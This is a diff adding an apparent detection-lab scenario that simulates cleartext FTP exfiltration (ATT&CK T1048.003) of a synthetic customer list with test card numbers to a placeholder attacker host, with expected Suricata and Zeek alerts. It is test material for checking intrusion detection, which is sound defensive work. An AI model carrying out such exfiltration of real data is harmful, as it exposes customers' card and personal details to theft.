@@ -1,0 +1,9 @@
+title: Cleartext exfiltration
+kind: attack
+technique: T1048.003
+description: The client uploads a synthetic customer list with test card numbers over FTP.
+source: client-01
+target: attacker
+command: [python3, /opt/lab/act.py, ftp_exfil, "{attacker}"]
+cleanup: [rm, -f, /tmp/customers.csv]
+expect: { suricata: [9000005], zeek: [] }
